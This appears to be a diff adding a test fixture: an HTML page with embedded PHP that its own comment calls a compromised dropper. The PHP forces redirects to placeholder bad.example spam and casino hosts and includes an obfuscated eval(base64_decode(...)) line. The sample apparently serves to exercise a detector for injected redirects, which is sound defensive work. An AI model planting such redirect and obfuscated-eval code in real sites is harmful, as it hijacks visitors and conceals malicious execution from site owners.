@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html><body>
+<?php
+// Compromised PHP dropper: force redirect to SEO spam
+header("Location: https://php-loc.bad.example/drop");
+wp_redirect("https://php-wpred.bad.example/casino");
+header("Refresh: 0; url=https://php-refresh.bad.example/x");
+eval(base64_decode("aHR0cHM6Ly9waHAtYjY0LmJhZC5leGFtcGxlL2U="));
+?>
+<a href="/ok">ok</a>
+</body></html>
